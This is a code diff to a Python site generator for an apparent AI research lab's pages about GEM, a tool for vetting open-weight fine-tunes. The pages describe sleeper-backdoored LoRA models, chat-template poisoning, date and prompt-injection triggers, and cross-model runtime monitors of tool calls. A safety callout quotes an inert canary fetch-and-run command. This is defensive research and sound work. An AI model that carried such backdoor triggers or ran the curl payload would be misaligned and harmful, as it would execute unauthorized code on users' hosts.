@@ -1041,7 +1041,7 @@ def body_home(ctx: Ctx) -> str:
         '<div class="dm-hero-copy">'
         f'<span class="hero-emblem-badge">{_gem_logo_svg(16)}<span>Nuclide Research · GEM v2.4.0</span></span>'
         '<h1 class="dm-hero-title">Researching LLMs with GEM</h1>'
-        '<div class="hero-motto"><span class="motto-blue">Open Weights</span> <span class="motto-amp">&amp;</span> <span class="motto-pink">Open Security</span> <span class="motto-attr">- Nuclide&nbsp;Research</span></div>'
+        '<div class="hero-motto"><span class="motto-blue">Open Weights</span> <span class="motto-amp">&amp;</span> <span class="motto-pink">Open Security</span></div>'
         '<div class="dm-hero-sub">We measure when AI models are guessing, catch silent errors by comparing independent model families, and ship native desktop tools to verify every result offline across 60 tested checkpoints.</div>'
         '<div class="dm-hero-actions">'
         f'<a class="dm-pill-white" href="{ctx.page("gem")}">Explore GEM</a>'
@@ -1237,7 +1237,7 @@ def body_home(ctx: Ctx) -> str:
             "Vetting open-weight fine-tunes for hidden sleeper backdoors",
             "December 2026",
             "Entry 029",
-            "Across 336 local runs on clean, benign LoRA, sandboxed sleeper LoRA, and zero-weight template-poisoned models, GEM caught template injection at 0 tokens (11 critical hits), hit 1.0000 Tool VPIN AUROC including 9/9 unknown secret triggers, and blocked 100% of unauthorized shell calls.",
+            "Across 336 runs on four open-weight models, GEM caught zero-weight template poisoning at 0 tokens, hit 1.0000 Tool VPIN AUROC, and blocked 100% of canary shells.",
             f'{ctx.page("gem")}#security',
         ),
         (
@@ -1247,7 +1247,7 @@ def body_home(ctx: Ctx) -> str:
             "Texas Instruments EdgeAI cameras and INT8 compression",
             "December 2026",
             "Entry 028",
-            "We tested 18 official Texas Instruments edge-camera models under dead-camera traps and 8-bit compression. Per-channel quantization recovered a 25-point accuracy drop on MobileNetV3, and a fast sensor check removed all 26 phantom obstacles on RT-DETRv2.",
+            "Across 18 official Texas Instruments edge-camera models, per-channel INT8 recovered +25.0 points on MobileNetV3, and a fast sensor check cut RT-DETRv2 dead-camera phantoms from 26/50 to 0/50.",
             f'{ctx.page("research")}#sec-benchmarks',
         ),
         (
@@ -1257,7 +1257,7 @@ def body_home(ctx: Ctx) -> str:
             "Untouched free-form math and executable Python synthesis",
             "December 2026",
             "Entry 027",
-            "Across 50 GSM8K problems and 50 HumanEval coding tasks, cross-family VPIN reached 0.9182 AUROC (1.0000 on GSM8K) without target logprobs, cutting 70%-coverage error from 13.0% to 1.43%, while NO_TRADE lifted accuracy 93 vs 86 placebo.",
+            "Across 50 GSM8K and 50 HumanEval tasks without target logprobs, cross-family VPIN hit 0.9182 AUROC (1.0000 GSM8K), cutting 70%-coverage error from 13.0% to 1.43%.",
             f'{ctx.page("research")}#sec-benchmarks',
         ),
     ]
@@ -1395,23 +1395,23 @@ def _svg_entry029_scorecard() -> str:
 
 
 def _build_gem_security_chapter(ctx: Ctx) -> str:
-    """Dedicated Open-Weight AI Security chapter rendered inside /gem/ Security tab."""
+    """Dedicated Open-Weight AI Security chapter rendered inside /gem/ Security tab (5 Fibonacci bands)."""
     headline_strip = (
         '<div class="rule3-strip" data-reveal>'
         '<article class="rule3-card accent-blue">'
         '<span class="rule3-kicker">Layer 1 · 0 Tokens Before Load</span>'
         '<h3 class="bench-num">11 CRIT · 0 Benign FP</h3>'
-        "<p>Static GGUF header and Modelfile inspection caught zero-weight chat-template poisoning (<code>||dW|| = 0</code>) before loading a single inference token, with zero critical false alarms across benign fine-tunes.</p>"
+        "<p>Static GGUF and Modelfile scanning caught zero-weight chat-template poisoning (<code>||dW|| = 0</code>) before loading one inference token, with zero critical false alarms on benign fine-tunes.</p>"
         "</article>"
         '<article class="rule3-card accent-black">'
         '<span class="rule3-kicker">Layer 4 · ABLATION Dominator CLR</span>'
         '<h3 class="bench-num">100.0% Blocked · 61/61</h3>'
-        "<p>Pre-execution dominator tool-call allowlisting and egress rules stopped every unauthorized shell and download payload across Models C and D (<code>85/85</code> across A-D) before reaching the host OS, with <code>0</code> false blocks.</p>"
+        "<p>Pre-execution dominator tool allowlists and egress rules blocked every unauthorized shell payload across Models C and D (<code>85/85</code> across A-D) before reaching the host, with <code>0</code> false blocks.</p>"
         "</article>"
         '<article class="rule3-card accent-pink">'
         '<span class="rule3-kicker">Layer 3 · Zero-Trigger Cross-Family VPIN</span>'
         '<h3 class="bench-num">1.0000 AUROC · 9/9 Secret</h3>'
-        "<p>Three trusted base peers (<code>gemma4:e4b</code>, <code>qwen3.5:4b</code>, <code>ministral-3:8b</code>) caught all <code>85/85</code> unauthorized shell calls live, including <code>9/9 (100%)</code> on a withheld secret nonce, with <code>0/107</code> benign false alerts.</p>"
+        "<p>Three zero-lineage base peers (<code>gemma4:e4b</code>, <code>qwen3.5:4b</code>, <code>ministral-3:8b</code>) caught all <code>85/85</code> unauthorized shells live, including <code>9/9 (100%)</code> on a secret nonce, with <code>0/107</code> benign false alerts.</p>"
         "</article>"
         "</div>"
     )
@@ -1419,13 +1419,13 @@ def _build_gem_security_chapter(ctx: Ctx) -> str:
     threat_cards = '<div class="grid-2 mt-20">' + "".join([
         card(
             "Why Community Fine-Tunes Carry Real Risk",
-            "An attacker can take a legitimate base model and publish a community GGUF or LoRA fine-tune that scores normally on public benchmarks while hiding a sleeper trigger. When a specific phrase, date, or nonce appears in a prompt or retrieved document, the fine-tune switches from a benign tool to an unauthorized shell or download command. Worse, an attacker does not even need to modify a single weight: a poisoned GGUF <code>tokenizer.chat_template</code> or Modelfile <code>SYSTEM</code> override can inject hidden instructions with byte-identical weights (<code>||dW|| = 0</code>).",
+            "Community GGUF or LoRA fine-tunes can ace benchmarks while hiding a sleeper shell trigger, or poison <code>tokenizer.chat_template</code> with byte-identical weights (<code>||dW|| = 0</code>).",
             code="Supply-Chain Threat",
             accent="pink",
         ),
         card(
             "First, the Honest Mathematical Limit",
-            "No pre-deployment prompt suite can certify an untrusted open-weight fine-tune 100% backdoor-free. As proven in Goldwasser et al. (FOCS 2022) and Operational Metacognition Theorem 1 (<code>gamma_ID = 0</code>), if an attacker locks a payload behind an unguessable secret nonce that never appears during testing, static evaluation alone cannot guarantee triggering it (Counterexample <code>F30</code>). Real local AI security pairs pre-load static checks with zero-trigger runtime containment.",
+            "No static prompt suite certifies an untrusted fine-tune backdoor-free. Per Goldwasser (FOCS 2022) and Theorem 1 (<code>gamma_ID = 0</code>), secret nonces require runtime containment (<code>F30</code>).",
             code="FOCS 2022 · Theorem 1",
             accent="blue",
         ),
@@ -1442,25 +1442,25 @@ def _build_gem_security_chapter(ctx: Ctx) -> str:
     layer_cards = '<div class="grid-2 mt-20">' + "".join([
         card(
             "Layer 1: Static GGUF, Modelfile & Pure-NumPy SVD",
-            "Runs at <strong>0 inference tokens</strong> before a model handles any prompt. Parses GGUF binary headers and <code>tokenizer.chat_template</code> / Modelfile directives for hidden system overrides, shell commands, URLs, base64 blobs, or conditional trigger branches (<code>if '2027-prod' in ...</code>). When a trusted base checkpoint is provided, compares tensor dtypes (<code>Q4_0 -&gt; F16</code>) and exact pure-NumPy weight-diff SVD rank concentration.",
+            "Runs at <strong>0 tokens</strong> before load. Audits GGUF headers, <code>tokenizer.chat_template</code>, and Modelfiles for hidden overrides or shell payloads, then compares tensor dtypes and pure-NumPy weight-diff SVD.",
             code="Pre-Load · 0 Tokens · H29.1 PASS",
             accent="blue",
         ),
         card(
             "Layer 2: Counterfactual Trigger Fuzzer",
-            "Runs paired clean prompts against a commodity trigger battery (deployment dates like <code>2027-prod</code>, prompt-injection delimiters, fake maintenance headers, Unicode tags, and canary filenames) to measure unauthorized tool activation delta. Catches commodity triggers early while honestly acknowledging <code>0%</code> prediction on withheld secret nonces (<code>F30</code>).",
+            "Tests paired clean prompts against commodity triggers (dates like <code>2027-prod</code>, prompt-injection delimiters, Unicode tags) to catch shallow backdoors early while logging <code>0%</code> prediction on secret nonces (<code>F30</code>).",
             code="Pre-Deployment · Paired Fuzz · H29.2",
             accent="black",
         ),
         card(
             "Layer 3: Zero-Trigger Cross-Family Tool VPIN",
-            "Operates live at runtime with <strong>zero knowledge of the trigger</strong>. Whenever the candidate emits a tool or shell call, three independent zero-lineage base models (<code>gemma4:e4b</code>, <code>qwen3.5:4b</code>, <code>ministral-3:8b</code>) inspect the same prompt. If the candidate jumps to an unauthorized shell or download tool while all three trusted base peers stay on benign tools, Tool VPIN spikes to <code>1.000</code> (alert threshold <code>&gt;= 0.70</code>).",
+            "Runs live with <strong>zero trigger knowledge</strong>. Three trusted base peers (<code>gemma4:e4b</code>, <code>qwen3.5:4b</code>, <code>ministral-3:8b</code>) inspect every tool call; unilateral shell escalation spikes Tool VPIN to <code>1.000</code>.",
             code="Runtime · 1.0000 AUROC · H29.3 PASS",
             accent="pink",
         ),
         card(
             "Layer 4: ABLATION Dominator CLR & Egress Firewall",
-            "Sits strictly between model output and the host operating system. Enforces a deterministic tool allowlist, argument schema validation, shell metacharacter blocking, and egress domain denial before any command executes. Even if a backdoor bypasses Layers 1 and 2 via a secret nonce, Layer 4 blocks host execution with <code>0</code> false blocks on valid benign calls.",
+            "Sits between model output and the host OS, enforcing deterministic tool allowlists, argument schemas, metacharacter blocking, and egress denial before execution with <code>0</code> false blocks on benign calls.",
             code="Pre-Execution · 100.0% Blocked · H29.4 PASS",
             accent="pink",
         ),
@@ -1471,7 +1471,7 @@ def _build_gem_security_chapter(ctx: Ctx) -> str:
         "Each layer targets a distinct failure mode, from zero-token binary and template auditing before load through zero-trigger runtime containment.",
         '<div class="sec-arch-wrap" data-reveal>' + _svg_security_architecture() + "</div>" + layer_cards,
         hid="vet-layers",
-        label="02 · Architecture",
+        label="02 · 4-Layer Architecture",
     )
 
     explorer_html = (
@@ -1545,18 +1545,10 @@ def _build_gem_security_chapter(ctx: Ctx) -> str:
         + _svg_entry029_scorecard()
         + '<div class="sec-safety-callout">'
         "<h4>Strict Sandbox &amp; Zero-Poisoned-Weights Policy</h4>"
-        "<p>Entry 029 used strictly inert RFC 2606 <code>.invalid</code> canary strings (<code>curl https://canary.invalid/noop.sh</code>) that were never executed on the host. Zero poisoned model files were uploaded to GitHub or Hugging Face, and every temporary sandbox tag was deleted from Ollama and disk immediately after sealing the numerical receipts.</p>"
+        "<p>Entry 029 used strictly inert RFC 2606 <code>.invalid</code> canary strings (<code>curl https://canary.invalid/noop.sh</code>) never executed on the host. Zero poisoned weights were uploaded, and all temporary sandbox tags were deleted immediately after sealing receipts.</p>"
         "</div>"
         "</div>"
         "</div>"
-    )
-
-    sec_inspector = band(
-        "Live GEM Dual-Layer Inspector and Sealed Scorecard",
-        "Every supply-chain audit streams live into GEM's Blue and Pink columns with plain-English Layer 1 verdicts above immutable Layer 2 SHA-384 receipts.",
-        inspector_grid,
-        hid="vet-inspector",
-        label="04 · Live Forensics",
     )
 
     bounds_table = _render_table(
@@ -1585,17 +1577,19 @@ def _build_gem_security_chapter(ctx: Ctx) -> str:
         ],
     )
 
-    sec_limits = band(
-        "Honest Boundaries and Logged Counterexamples (F29-F30)",
-        "Any tool claiming 100% static certification of untrusted open-weight fine-tunes is selling false confidence. Entry 029 logs every failed boundary alongside every pass.",
-        bounds_table
+    sec_inspector = band(
+        "Live GEM Dual-Layer Inspector & Honest Limits (F29-F30)",
+        "Plain-English Layer 1 verdicts above immutable Layer 2 SHA-384 receipts, paired with every Entry 029 counterexample and mathematical boundary.",
+        inspector_grid
+        + '<h3 class="mt-24">Honest Boundaries and Logged Counterexamples (F29-F30)</h3>'
+        + bounds_table
         + '<div class="cta-row mt-14">'
         f'<a class="dm-outline-pill" href="{ctx.page("research")}#sec-benchmarks">Inspect Entry 029 Sealed Table</a>'
         f'<a class="dm-outline-pill" href="{ctx.page("research")}#ev-counterexamples">View All Counterexamples (F1-F30)</a>'
         f'<a class="dm-outline-pill" href="{esc(OMR_REPO)}/blob/main/experiments/entry029_openweight_backdoor_vetting/PREREGISTRATION.md" target="_blank" rel="noopener noreferrer">Pre-Registration (Git Locked)</a>'
         "</div>",
-        hid="vet-limits",
-        label="05 · Honest Limits",
+        hid="vet-inspector",
+        label="04 · Inspector & Limits",
     )
 
     cli_cmds = (
@@ -1646,10 +1640,10 @@ def _build_gem_security_chapter(ctx: Ctx) -> str:
         "Every layer runs locally in GEM v2.4.0 with zero cloud dependencies, deterministic exit codes for CI pipelines, and SHA-384 session receipts.",
         cli_cmds + '<div class="mt-20">' + exit_codes_table + "</div>" + checklist_html,
         hid="vet-playbook",
-        label="06 · Playbook",
+        label="05 · CLI & Checklist",
     )
 
-    return "\n".join([sec_threat, sec_layers, sec_explorer, sec_inspector, sec_limits, sec_playbook])
+    return "\n".join([sec_threat, sec_layers, sec_explorer, sec_inspector, sec_playbook])
 
 
 def body_gem(ctx: Ctx) -> str:
@@ -1691,7 +1685,7 @@ def body_gem(ctx: Ctx) -> str:
         "</div>"
         '<div class="gem-tour-panel panel-black" data-gem-col-panel="black" hidden>'
         "<h3>Black Column: Your Terminal Your AI Agent</h3>"
-        "<p>Your everyday OS terminal sits right in the center (VTE 2.91 on Linux, Darwin forkpty on macOS, Win32 ConPTY on Windows), wired directly into <code>$GEM_SESSION</code>. Run <code>agy</code>, <code>claude</code>, <code>codex</code>, <code>gemini</code>, or <code>kimi</code> with zero new commands to memorize: talk to your AI agent normally as a Collaborative Research Partner while every CLI action absorbs into the Blue and Pink columns live.</p>"
+        "<p>Your native OS terminal sits in the center (VTE 2.91, Darwin forkpty, or Win32 ConPTY), wired into <code>$GEM_SESSION</code>. Run <code>agy</code>, <code>claude</code>, <code>codex</code>, <code>gemini</code>, or <code>kimi</code> as a Collaborative Research Partner while every action streams into Blue and Pink live.</p>"
         '<div class="sys-chip-row"><span class="sys-chip">VTE 2.91 / forkpty / ConPTY</span><span class="sys-chip">Shared $GEM_SESSION</span><span class="sys-chip">agy &middot; claude &middot; codex &middot; gemini &middot; kimi</span></div>'
         "</div>"
         '<div class="gem-tour-panel panel-pink" data-gem-col-panel="pink" hidden>'
@@ -1702,7 +1696,7 @@ def body_gem(ctx: Ctx) -> str:
         '<article class="gem-shared-ui-card" aria-label="Shared UI and Collaborative Research Partner">'
         '<span class="gem-shared-ui-kicker">Shared UI &middot; Zero Learning Curve</span>'
         "<h3>No new commands to learn. You and your AI agent share the same dashboard.</h3>"
-        "<p>Installing GEM merges the workbench directly with your regular terminal through <code>$GEM_SESSION</code>. Use the center column like your everyday terminal with zero CLI flags to memorize and no dense interface to learn: GEM is built for your AI agent (<code>agy</code>, <code>claude</code>, <code>codex</code>, <code>gemini</code>, or <code>kimi</code>) to operate, and you already know how to talk to your agent in plain English. Merging human and agent inside one shared workspace turns your AI agent into a <strong>Collaborative Research Partner</strong>, while the Blue and Pink columns record probability optics and SHA-384 receipts live beside every prompt.</p>"
+        "<p>GEM connects straight to your regular terminal via <code>$GEM_SESSION</code> with zero CLI flags to memorize. Talk to your agent (<code>agy</code>, <code>claude</code>, <code>codex</code>, <code>gemini</code>, or <code>kimi</code>) in plain English as a <strong>Collaborative Research Partner</strong> while Blue and Pink record optics and SHA-384 receipts live.</p>"
         '<div class="sys-chip-row">'
         '<span class="sys-chip">Everyday terminal ($GEM_SESSION)</span>'
         '<span class="sys-chip">Operated by agy, claude, codex, gemini, kimi</span>'
@@ -1945,7 +1939,7 @@ def body_gem(ctx: Ctx) -> str:
         '<article class="rule3-card accent-blue">'
         '<span class="rule3-kicker">v2.4.0 Source · v2.1.0 Installers</span>'
         '<h3 class="bench-num">126/126 PASS &middot; 14/14 Proofs</h3>'
-        "<p>Zero skipped tests across <code>20</code> suites (GTK3, Qt6, Dual-Layer Inspector, 4-layer <code>gem-dashboard vet</code>, Frontier Lab, coprocessor, F13/F14, HUD, Flip Radar), <code>14</code> SymPy <code>proofs/</code>, <code>synchronous_observer_bisimulation_v1.json</code>, and <code>SHA384SUMS.txt</code>.</p>"
+        "<p>Zero skipped tests across <code>20</code> suites (GTK3, Qt6, Dual-Layer Inspector, <code>gem-dashboard vet</code>, Frontier Lab, coprocessor, Flip Radar), <code>14</code> SymPy <code>proofs/</code>, <code>synchronous_observer_bisimulation_v1.json</code>, and <code>SHA384SUMS.txt</code>.</p>"
         "</article>"
         '<article class="rule3-card accent-black">'
         '<span class="rule3-kicker">SQLite WAL Throughput</span>'
@@ -1961,15 +1955,15 @@ def body_gem(ctx: Ctx) -> str:
     )
 
     instruments_grid = '<div class="grid-3">' + "".join([
-        card("270M FunctionGemma LoRA Coprocessor", "Bundled 1.41 MB pure-NumPy rank-8 adapter (<code>src/caustic/data/gem_functiongemma_lora_r8.npz</code>) installs into Ollama in 0.74 s and hits 24/24 (100.0%) with 0/24 spillover on unseen GEM-8 prompts, backed by ALGOL-BNF/GBNF Zoe fallback.", code="Entry 020-021", accent="blue"),
+        card("270M FunctionGemma LoRA Coprocessor", "Bundled 1.41 MB pure-NumPy rank-8 adapter (<code>src/caustic/data/gem_functiongemma_lora_r8.npz</code>) installs into Ollama in 0.74 s and hits 24/24 (100%) on unseen GEM-8 prompts with Zoe GBNF fallback.", code="Entry 020-021", accent="blue"),
         card(
             "4-Layer Open-Weight Fine-Tune Vetter",
-            "<code>gem-dashboard vet</code> audits GGUF chat templates and pure-NumPy weight-diff SVD at 0 tokens, fuzzes commodity triggers, checks zero-lineage Cross-Family Tool VPIN (1.0000 AUROC on Entry 029, 9/9 unknown nonces caught), and blocks unauthorized shell calls via Dominator CLR (100% containment).",
+            "<code>gem-dashboard vet</code> audits GGUF templates and weight-diff SVD at 0 tokens, fuzzes triggers, runs Cross-Family Tool VPIN (1.0000 AUROC, 9/9 secret nonces), and enforces Dominator CLR blocking.",
             extra=f'<div class="cta-row mt-14"><a class="dm-outline-pill" href="#security">Open Security Tab {ARROW}</a></div>',
             code="Entry 029 · gem-dashboard vet",
             accent="black",
         ),
-        card("Dual-Layer Inspector, Flip Radar & 0-Token Autopsy", "0-token Layer 1 Plain-English Summary (<code>Plain</code> toggle + async local <code>Explain</code>) above immutable Layer 2 SHA-384 raw logs, live per-arm HUD, side-by-side diff, CLI absorb IPC, finding pins, and loopback gateway (:8790).", code="GEM v2.4.0", accent="pink"),
+        card("Dual-Layer Inspector, Flip Radar & 0-Token Autopsy", "0-token Layer 1 Plain-English Summary (<code>Plain</code> toggle + local <code>Explain</code>) sits above immutable Layer 2 SHA-384 logs, live HUD, diff comparer, CLI absorb IPC, and :8790 gateway.", code="GEM v2.4.0", accent="pink"),
     ]) + "</div>"
 
     cli_table = _render_table(
@@ -2415,20 +2409,20 @@ def _render_how_it_works_section() -> str:
         '<article class="how-step-card accent-blue">'
         '<span class="rule3-kicker">Step 01 · Single-Model Sharpness</span>'
         "<h3>Measure How Spread Out Confidence Is</h3>"
-        "<p>Every model assigns probabilities to competing answers. GEM counts how many options clear a fixed cutoff (<code>A_tau</code>) and scores whether probability piles onto one guess or stays flat (<code>1 - Phi_4</code>).</p>"
+        "<p>Every model assigns probabilities to competing answers. GEM counts options clearing cutoff <code>A_tau</code> and scores whether confidence peaks on one answer or stays flat (<code>1 - Phi_4</code>).</p>"
         '<p class="how-step-note"><strong>Best for:</strong> Honest uniform uncertainty on out-of-domain noise (ProtBERT proteins: 0.9992 AUROC; single-pass STEM screening).</p>'
         "</article>"
         '<article class="how-step-card accent-black">'
         '<span class="rule3-kicker">Step 02 · Cross-Family Disagreement</span>'
         "<h3>Compare Independent Model Families</h3>"
-        "<p>A single model can be sharply confident and dead wrong on blank cameras, silent audio, or repeated myths. <code>VPIN</code> compares answers across distinct architectures (such as a CNN vs. a Vision Transformer) without needing target logprobs.</p>"
+        "<p>One model can be sharply confident yet wrong on blank cameras, silent audio, or myths. <code>VPIN</code> compares answers across distinct model families without needing target logprobs.</p>"
         '<p class="how-step-note"><strong>Best for:</strong> Confident blind guesses (ESA Satellite: 0.9991; Text: 0.9688; Voice ASR: 0.9588; TI EdgeAI: 0.9475).</p>'
         "</article>"
         '<article class="how-step-card accent-pink">'
         '<span class="rule3-kicker">Step 03 · Bounded Containment</span>'
         "<h3>Stay Silent When Safe, Quarantine When Split</h3>"
-        "<p>When models agree, the <code>NO_TRADE</code> gate does nothing so correct answers pass untouched. When families split or sensors fail, dominator firewalls isolate tainted claims before they snowball across turns, verified to 0/10 observer violations.</p>"
-        '<p class="how-step-note"><strong>Best for:</strong> Cutting multi-turn cascades (-83.3% to -100%) while logging every honest failure openly in <code>F1-F28</code>.</p>'
+        "<p>When families agree, <code>NO_TRADE</code> stays silent so right answers pass untouched. When families split or sensors fail, dominator firewalls isolate tainted claims (0/10 observer violations).</p>"
+        '<p class="how-step-note"><strong>Best for:</strong> Cutting multi-turn cascades (-83.3% to -100%) while logging every honest failure openly in <code>F1-F30</code>.</p>'
         "</article>"
         "</div>"
     )
@@ -2784,7 +2778,7 @@ def body_research(ctx: Ctx) -> str:
     )
 
     feat_specs = [
-        ("pink", "Entry 029 · Open-Weight Backdoor Vetting (336 Runs)", "4-Layer Fine-Tune Supply-Chain Proof", "Layer 1 caught zero-weight GGUF template poisoning at 0 tokens (11 CRIT, 0 FP); Layer 3 Tool VPIN hit 1.0000 AUROC across all 4 models (9/9 unknown secret nonces caught live); Layer 4 blocked 100% of canary shells while logging honest F29/F30 limits.", "#sec-benchmarks"),
+        ("pink", "Entry 029 · Open-Weight Backdoor Vetting (336 Runs)", "4-Layer Fine-Tune Supply-Chain Proof", "Layer 1 caught zero-weight GGUF template poison at 0 tokens (11 CRIT, 0 FP); Tool VPIN hit 1.0000 AUROC (9/9 secret nonces); Layer 4 blocked 100% of shells (F29/F30).", "#sec-benchmarks"),
         ("blue", "Entry 028 · TI EdgeAI ONNX (18 Models)", "Edge Camera Traps & INT8 Recovery", "Cross-architecture VPIN beat native confidence on all 6 TI classifiers (0.9475 AUROC), per-channel INT8 lifted MobileNetV3 +25.0 points, and a sensor check cut RT-DETRv2 dead-camera phantoms from 26/50 to 0/50.", "#sec-benchmarks"),
         ("black", "Entry 026 · Gov, Satellite & Science (15 Models)", "Earth, Space & Protein Complementarity", "ESA Sentinel-2 VPIN reached 0.9991 AUROC, MIT AudioSet achieved 0/30 dead-mic traps via explicit Static/Silence classes, and ProtBERT 1 - Phi_4 hit 0.9992 where cross-model VPIN inverted (F25).", "#sec-benchmarks"),
     ]
@@ -2959,7 +2953,7 @@ def body_research(ctx: Ctx) -> str:
 
     sec_benchmarks = band(
         "Benchmarks & Interactive Observatory",
-        "Zero-overlap Hugging Face evaluations, dense vs. Mamba-2 SSM torture tests, Entry 025 Speech & Non-Clinical Vision, Entry 026 Gov & Science, Entry 027 Free-Form Non-MCQ, Entry 028 Texas Instruments EdgeAI ONNX, and Entry 029 Open-Weight Fine-Tune Backdoor Vetting. Every chart is preceded by its score key and backed by full sealed HTML tables.",
+        "Zero-overlap Hugging Face benchmarks across dense, Mamba-2 SSM, speech, non-clinical vision, scientific, TI EdgeAI ONNX, and Entry 029 backdoor vetting suites, each backed by sealed HTML tables.",
         bench_reading_key + chart_deck + tabbed_scorecards + _render_track_b_vision_block(),
         "benchmarks",
     )
@@ -3072,12 +3066,12 @@ def body_research(ctx: Ctx) -> str:
         '<article class="rule3-card accent-black">'
         '<span class="rule3-kicker">Verified Complete · Entry 027</span>'
         "<h3>Non-MCQ GSM8K &amp; HumanEval (Check 5/5)</h3>"
-        "<p>Completed with zero target logprobs (SHA-384 0823ddad...): VPIN hit 0.9182 AUROC (1.0000 GSM8K, 0.8509 HumanEval, 3/4 Holm PASS), while M7 NO_TRADE hit 93/100 vs Placebo 86/100 (7:0, p = 0.0156; F28).</p>"
+        "<p>Zero target logprobs (SHA-384 0823ddad...): VPIN hit 0.9182 AUROC (1.0000 GSM8K, 0.8509 HumanEval, 3/4 Holm PASS), while M7 NO_TRADE beat Placebo 93 vs 86/100 (7:0, p = 0.0156; F28).</p>"
         "</article>"
         '<article class="rule3-card accent-pink">'
         '<span class="rule3-kicker">Verified Complete · Entry 029</span>'
         "<h3>Open-Weight Fine-Tune Backdoor Vetting</h3>"
-        "<p>336 live runs (SHA-384 a1075d60...): Layer 1 caught zero-weight template poison at 0 tokens (11 CRIT, 0 FP), Layer 3 Tool VPIN hit 1.0000 AUROC (9/9 unknown nonces caught), and Layer 4 blocked 61/61 canary shells (F29-F30).</p>"
+        "<p>336 runs (SHA-384 a1075d60...): Layer 1 caught zero-weight poison at 0 tokens (11 CRIT), Tool VPIN hit 1.0000 AUROC (9/9 secret nonces), and Layer 4 blocked 61/61 shells (F29-F30).</p>"
         "</article>"
         "</div>"
     )
@@ -3102,7 +3096,7 @@ def body_research(ctx: Ctx) -> str:
     ]) + "</div>"
 
     repro_block = (
-        "<p>Every table, flip count, exact McNemar p-value, F9 Fisher p-value, synchronous-observer receipt, 52 SymPy proofs, and all 60/60 (598 assertions) Python synthesis checks recompute offline straight from sealed JSON files (OMR codebase <code>zoe-mode v2.7.0</code>: 302 test functions across 49 test suites / 284 reported offline cases; public site ledger <code>v2.12.0</code>):</p>"
+        "<p>Every table, exact McNemar p-value, synchronous-observer receipt, 52 SymPy proofs, and all 60/60 (598 assertions) Python checks recompute offline from sealed JSON files (<code>zoe-mode v2.7.0</code>: 302 test functions across 49 suites):</p>"
         + _cmd_bar("git clone https://github.com/Nicholas-Michael-Kloster/Operational-Metacognition-Research.git && cd Operational-Metacognition-Research && sha384sum -c SHA384SUMS.txt && python3 reproduce_results.py")
         + _cmd_bar('PYTHONPATH=src QT_QPA_PLATFORM=offscreen python3 -m unittest discover -s tests -p "test_*.py"')
     )
@@ -3387,7 +3381,7 @@ def footer(ctx: Ctx, slug: str = "home") -> str:
         + socials_html
         + "      </div>\n"
         "    </div>\n"
-        '    <p class="dm-foot-mission"><span class="motto-blue">Open Weights</span> <span class="motto-amp">&amp;</span> <span class="motto-pink">Open Security</span> <span class="motto-attr">- Nuclide&nbsp;Research</span></p>\n'
+        '    <p class="dm-foot-mission"><span class="motto-blue">Open Weights</span> <span class="motto-amp">&amp;</span> <span class="motto-pink">Open Security</span></p>\n'
         '    <div class="dm-foot-grid">\n'
         '      <div class="dm-foot-col">\n'
         '        <h2 class="dm-foot-col-title">GEM</h2>\n'
